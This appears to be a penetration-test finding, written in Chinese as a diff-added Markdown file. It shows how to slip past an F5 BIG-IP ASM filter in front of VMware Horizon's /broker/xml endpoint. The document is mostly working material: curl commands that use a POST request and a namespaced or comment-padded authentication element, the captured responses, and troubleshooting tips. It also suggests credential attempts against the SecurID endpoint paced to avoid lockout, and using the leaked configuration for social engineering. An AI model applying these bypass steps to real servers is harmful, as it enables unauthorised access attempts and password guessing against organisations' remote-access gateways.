@@ -1,0 +1,92 @@
+## 结论
+Horizon Connection Server 的 Broker XML API `POST /broker/xml` 在 F5 BIG-IP ASM 前置下未认证可达：
+F5 的防护是「URL×方法（GET/OPTIONS/PUT 拦）」+「请求体字面串 `<do-submit-authentication`」两段，
+而 Horizon 按 XML **local-name** 解析元素，于是 POST 方法本身 + 命名空间前缀（或注释填充）
+即可把 `<do-submit-authentication>` 直接投递到认证后端。结果是边缘对认证面的防护被绕过：
+匿名可读 broker 标识与客户端安全配置，并可直接对 SecurID 口令端点做凭据尝试。
+
+## 前置条件
+- 目标为 VMware Horizon Connection Server（`/broker/xml`、`/portal/webclient/`、`/view-vlsi/` 等已知路径）。
+- 前置 F5 BIG-IP ASM：`GET /broker/xml` 返回固定长度 HTML「Request Rejected」（本例 403 / 245B / 带 support ID）。
+- 无需任何账号 / Cookie / CSRF token（`csrfCheck=false`）；仅需 443 网络可达。
+- curl 必须 `-k --noproxy '*'`，否则代理页会造出假 403/假 200。
+
+## 复现步骤
+
+### 0) 基线：确认是边缘拦，不是端点不存在
+```bash
+curl -sk --noproxy '*' -o base.html -w '%{http_code} %{size_download}\n' https://<HOST>/broker/xml
+# 403 245B  <title>Request Rejected</title> ... Your support ID is: <id>
+```
+
+### 1) POST 方法绕过 → 未认证读配置
+```bash
+curl -sk --noproxy '*' -D - -o cfg.xml -X POST https://<HOST>/broker/xml \
+  -H 'Content-Type: text/xml; charset=UTF-8' \
+  --data-binary "<?xml version='1.0' encoding='UTF-8'?><broker version='15.0'><get-configuration/></broker>"
+```
+响应（实测 200 / 1329B）：
+```xml
+<configuration>
+  <result>ok</result>
+  <broker-guid>9182d28d-4c0e-4086-a2a4-7b4b44ff7797</broker-guid>
+  <client-configuration>... clientHideServerInformation=false ...
+      clientHideDomainList=false ... alwaysSendRdsLicense=true ...</client-configuration>
+  <authentication><screen><name>securid-passcode</name></screen></authentication>
+</configuration>
+```
+同时下发 `Set-Cookie: JSESSIONID=...`。
+
+### 2) 校准请求体签名
+直接提交认证 XML（字面标签）→ **403 / 245B Request Rejected**：
+```xml
+<broker version='15.0'><do-submit-authentication>...</do-submit-authentication></broker>
+```
+说明存在一条针对字面串 `<do-submit-authentication` 的请求体规则。
+
+### 3) 绕过：命名空间前缀（服务端按 local-name 匹配）
+```bash
+curl -sk --noproxy '*' -D - -X POST https://<HOST>/broker/xml \
+  -H 'Content-Type: text/xml; charset=UTF-8' --data-binary \
+"<?xml version='1.0' encoding='UTF-8'?><broker version='15.0'><x:do-submit-authentication xmlns:x='urn:probe'><screen><name>securid-passcode</name><params><param><name>username</name><values><value>probe_nonexistent_user_zzq</value></values></param><param><name>passcode</name><values><value>00000000</value></values></param></params></screen></x:do-submit-authentication></broker>"
+```
+响应（实测 200 / 705B）：
+```xml
+<submit-authentication><result>partial</result>
+  <authentication><screen><name>securid-passcode</name>
+    <params><param><name>error</name><values><value>Access Denied</value></values></param></params>
+  </screen></authentication></submit-authentication>
+```
+`Access Denied` + 用户名被真实校验 ⇒ 请求确实进到了 Horizon 认证后端，不是缓存/伪造。
+
+等价变体：同一 payload 前加 ≥8000 字节 XML 注释 `<!-- AAAA… -->`（实测两次同样 200 / 705B）。
+
+## 判据
+1. `GET /broker/xml` 403 拦截页，而 `POST /broker/xml` 200 出真实 XML。
+2. 字面 `<do-submit-authentication` → 403；带 `x:` 前缀 + xmlns 声明 → 200。
+3. 响应是 Horizon 的 `<result>partial</result>` + 业务错误，而非 HTML 拦截页。
+4. 全程无 CSRF token。
+
+## 边界（不要过度宣称）
+- 认证本身未破：`unauthenticated` / `windows-password` screen 被后端拒
+  `Incorrect authentication type requested.`；`get-desktops` / `get-launch-items` /
+  `get-authentication-status` 仍 `NOT_AUTHENTICATED`。
+- UTF-16 请求体被后端 `INVALID_XML` 拒（Input length = 1）。
+- 其他面（`/admin/`、`/mvc/v1/`、`/rest/config/v1/`、`/view-vlsi/`、`/portal/post.jsp`、
+  `/portal/nativeclient`、`/portal/webclient/` 目录）GET 与 POST 均 403 拦截页；
+  `/portal/webclient/index.html`、`/portal/resources/main.js` 为 200。
+
+## 价值
+- 未认证拿到 broker-guid、客户端安全策略（是否隐藏服务器信息/域列表、RDS license 行为）与认证方式，
+  为后续客户端侧攻击/社工提供内部标识与配置事实。
+- 打开公网直接对 SecurID 口令端点尝试的通道（注意频控与账号锁定，慢速单线程）。
+
+## 常见失败原因
+- 用了 GET（永远 403）；或 POST 但 Content-Type 不是 `text/xml`。
+- `xmlns:x` 声明缺失/位置错误 → 后端 INVALID_XML 或仍命中字面签名。
+- 用 `--data` 而不是 `--data-binary`，载荷被转义/截断。
+- 本机代理未 `--noproxy '*'`。
+
+## 版本提示
+与 VMSA-2023-0017（CVE-2023-34037/34038）影响面重合，但本条**未独立坐实目标版本**；
+引用 CVE 前需另取版本证据。
